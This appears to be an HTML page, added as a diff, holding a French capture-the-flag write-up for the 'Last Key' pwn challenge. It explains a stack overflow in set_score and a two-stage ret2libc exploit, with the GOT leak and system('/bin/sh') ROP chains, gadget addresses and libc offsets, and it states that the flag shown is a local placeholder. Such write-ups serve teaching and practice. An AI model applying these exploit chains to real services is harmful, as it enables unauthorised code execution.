@@ -1,0 +1,571 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — Last Key (Final Key)</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">pwn · ret2libc</div>
+    <h1>Last <span class="hl">Key</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>CTF — pwn</strong></span>
+      <span class="meta-item">Category <strong>Binary exploitation · ret2libc</strong></span>
+      <span class="meta-item">Cible <strong>last_key (ELF x86-64) · cible:1337</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      Mini-jeu en C vulnérable : après avoir gagné la partie (amener <code>@</code> sur l'œuf <code>*</code>),
+      on atteint la fonction <code>set_score</code> qui lit un pseudo dans un buffer de 16 octets avec
+      <code>fgets(..., 0x80, stdin)</code> &rarr; <strong>stack buffer overflow</strong>.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    Binaire sans canary et sans PIE, mais NX actif : on fait un <strong>ret2libc en 2 temps</strong>
+    (fuite de <code>puts</code> via la GOT, puis <code>system("/bin/sh")</code>). La libc étant fournie
+    (Ubuntu glibc 2.35-0ubuntu3.1), les offsets internes sont connus ; seule la base ASLR de la libc manque
+    et sera leakée à l'exécution.
+  </p>
+
+  <ol class="step-list">
+    <li><strong>Fuite libc</strong> — appeler <code>puts(puts@got)</code> pour imprimer l'adresse réelle de
+        <code>puts</code> en libc, puis retourner dans <code>set_score</code> pour redemander une saisie.</li>
+    <li><strong>Shell</strong> — avec la base libc connue, appeler <code>system("/bin/sh")</code> (avec un
+        <code>ret</code> d'alignement), obtenir un shell et lire <code>flag.txt</code>.</li>
+  </ol>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>Chaîne d'exploitation : <strong>gagner le jeu</strong> &rarr; atteindre le prompt vulnérable
+    <code>set_score</code> &rarr; <strong>leak GOT</strong> (base libc) &rarr; <strong>ret2libc</strong>
+    (<code>system("/bin/sh")</code>).</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <p>Protections du binaire (<code>checksec</code>) :</p>
+
+<div class="code-block">Arch:    amd64-64-little
+RELRO:   Full RELRO
+Stack:   <span class="comment">No canary found</span>
+NX:      enabled
+PIE:     <span class="comment">No PIE</span> (<span class="number">0x400000</span>)
+RUNPATH: ./glibc/      <span class="comment">(libc fournie : Ubuntu glibc 2.35-0ubuntu3.1)</span></div>
+
+  <p>
+    Points clés : <strong>pas de PIE</strong> &rarr; les adresses du binaire (gadgets, PLT, GOT) sont fixes.
+    <strong>Pas de canary</strong> &rarr; un débordement de pile n'est pas détecté.
+    <strong>NX</strong> &rarr; pas de shellcode sur la pile, donc ROP / ret2libc. La libc étant fournie,
+    les offsets internes sont connus ; seule la base ASLR de la libc manque et sera leakée.
+  </p>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ VULN ══ -->
+  <h2 class="w2">Vulnérabilité</h2>
+
+  <p>Fonction <code>set_score</code> (<code>0x401687</code>), appelée seulement après avoir gagné le jeu :</p>
+
+<div class="code-block"><span class="keyword">sub</span>    rsp,<span class="number">0x10</span>                 <span class="comment">; buffer local [rbp-0x10] = 16 octets</span>
+<span class="keyword">call</span>   getchar@plt             <span class="comment">; mange 1 octet du flux avant la lecture</span>
+<span class="keyword">lea</span>    rax,[rbp-<span class="number">0x10</span>]
+<span class="keyword">mov</span>    esi,<span class="number">0x80</span>                 <span class="comment">; fgets(buf, 0x80, stdin)  -&gt; jusqu'à 128 octets</span>
+<span class="keyword">call</span>   fgets@plt</div>
+
+  <p>
+    <code>fgets</code> autorise 128 octets dans un buffer de 16 &rarr; débordement de l'adresse de retour.
+    <strong>Offset = 16 (buffer) + 8 (saved rbp) = 24</strong> octets avant l'adresse de retour.
+  </p>
+
+  <h3>Deux contraintes pratiques</h3>
+
+  <ol class="step-list">
+    <li><strong>Atteindre le prompt vulnérable</strong> — <code>set_score</code> n'est atteint qu'après avoir
+        gagné. Chaque <code>r</code> déplace <code>@</code> d'une case ; <code>beat_game()</code> lit la carte
+        affichée et envoie exactement <code>position('*') − position('@')</code> fois <code>r</code>.</li>
+    <li><strong><code>getchar()</code> avant <code>fgets</code></strong> — il consomme 1 octet, donc chaque
+        payload est précédée d'un octet bidon (<code>'X'</code>).</li>
+  </ol>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT ══ -->
+  <h2 class="w3">Exploitation</h2>
+
+  <p>ret2libc classique, ROP sur gadgets fixes du binaire :</p>
+
+<div class="code-block">POP_RDI  = <span class="number">0x40178d</span>   <span class="comment">(pop rdi ; ret)</span>
+RET      = <span class="number">0x40101a</span>   <span class="comment">(ret, pour alignement de pile)</span>
+puts@plt = <span class="number">0x401100</span>
+puts@got = <span class="number">0x403f88</span>
+set_score= <span class="number">0x401687</span>   <span class="comment">(point de ré-entrée pour rejouer le prompt)</span></div>
+
+  <h3>Étape 1 — fuite libc</h3>
+
+  <p>
+    On appelle <code>puts(puts@got)</code> : la GOT contient l'adresse réelle de <code>puts</code> en libc,
+    que <code>puts</code> imprime. Puis on retourne dans <code>set_score</code> pour redemander une saisie
+    (boucle).
+  </p>
+
+<div class="code-block">[<span class="string">'A'</span>*<span class="number">24</span>]  POP_RDI  puts@got  puts@plt  set_score</div>
+
+  <p>
+    <code>base_libc = leak_puts − libc.symbols["puts"]</code> (<code>puts</code> à l'offset
+    <code>0x80ed0</code> dans la libc 2.35 fournie).
+  </p>
+
+  <h3>Étape 2 — shell</h3>
+
+  <p>
+    Avec la base libc connue, on appelle <code>system("/bin/sh")</code>. Un <code>ret</code> nu est ajouté
+    avant pour réaligner la pile sur 16 octets (sinon le <code>movaps</code> interne à <code>system</code>
+    segfault).
+  </p>
+
+<div class="code-block">[<span class="string">'A'</span>*<span class="number">24</span>]  RET  POP_RDI  <span class="keyword">&amp;</span><span class="string">"/bin/sh"</span>  <span class="keyword">&amp;</span>system</div>
+
+  <p>
+    <code>system = 0x50d60</code>, <code>"/bin/sh" = 0x1d8698</code> (offsets dans la libc fournie).
+    On obtient un shell et on lit <code>flag.txt</code>.
+  </p>
+
+  <div class="callout tip">
+    <span class="callout-icon">⚙️</span>
+    <span>L'exploit complet est dans <code>exploit.py</code> (pwntools) : <code>beat_game()</code> bat le jeu,
+    puis les deux chaînes ROP. Local : <code>python3 exploit.py</code> ;
+    distant : <code>python3 exploit.py REMOTE HOST=cible PORT=1337</code>.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FLAG ══ -->
+  <h2 class="w4">Flag</h2>
+
+  <p>
+    Le challenge est <strong>résolu techniquement</strong> (shell obtenu, exploit fiable), mais
+    <strong>le vrai flag n'est pas dans le matériel disponible</strong>. Le <code>flag.txt</code> du dossier
+    <code>challenge/</code> est un placeholder (<code>HTB{f4k3_fl4g_4_t35t1ng}</code>) et aucune instance
+    distante réelle n'a été jointe (<code>HOST=cible PORT=1337</code> sont des valeurs d'exemple). Lancé
+    contre l'instance officielle, la même payload imprimerait le flag réel.
+  </p>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Flag <strong>placeholder local</strong> — aucun vrai flag capturé. La valeur ci-dessous provient
+    du <code>flag.txt</code> de test fourni dans <code>challenge/</code>, pas d'une instance distante.</span>
+  </div>
+
+  <div class="flag-box">
+    <div class="flag-label">⚑ Flag (placeholder local)</div>
+    <div class="flag-value">HTB{<span class="word">f4k3_fl4g_4_t35t1ng</span>}</div>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>Gagner le jeu</td>
+      <td><span class="badge blue">beat_game() → set_score</span></td>
+      <td>Atteindre le prompt vulnérable</td>
+    </tr>
+    <tr>
+      <td>Débordement</td>
+      <td><span class="badge blue">fgets(16, 0x80) — offset 24</span></td>
+      <td>Contrôle de l'adresse de retour</td>
+    </tr>
+    <tr>
+      <td>Fuite libc</td>
+      <td><span class="badge blue">puts(puts@got) → re-entry</span></td>
+      <td>Base ASLR de la libc leakée</td>
+    </tr>
+    <tr>
+      <td>Shell</td>
+      <td><span class="badge green">ret2libc — system("/bin/sh")</span></td>
+      <td>Shell obtenu → lecture flag.txt</td>
+    </tr>
+  </table>
+
+  <table class="summary-table">
+    <tr><th>Protection</th><th>État</th></tr>
+    <tr><td>Full RELRO</td><td><span class="badge red">actif</span></td></tr>
+    <tr><td>Canary</td><td><span class="badge green">absent</span></td></tr>
+    <tr><td>NX</td><td><span class="badge red">actif</span></td></tr>
+    <tr><td>PIE</td><td><span class="badge green">absent (0x400000)</span></td></tr>
+  </table>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Fichiers clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Fichier</th><th>Rôle</th></tr>
+    <tr><td><code>exploit.py</code></td><td>Exploit pwntools final (ret2libc 2 temps)</td></tr>
+    <tr><td><code>challenge/last_key</code></td><td>Binaire vulnérable (no PIE, no canary)</td></tr>
+    <tr><td><code>challenge/glibc/libc.so.6</code></td><td>Libc fournie (Ubuntu glibc 2.35-0ubuntu3.1)</td></tr>
+    <tr><td><code>challenge/glibc/ld-linux-x86-64.so.2</code></td><td>Loader (RUNPATH <code>./glibc/</code>)</td></tr>
+    <tr><td><code>challenge/flag.txt</code></td><td>Placeholder</td></tr>
+  </table>
+
+  <hr>
+
+</div>
+</body>
+</html>
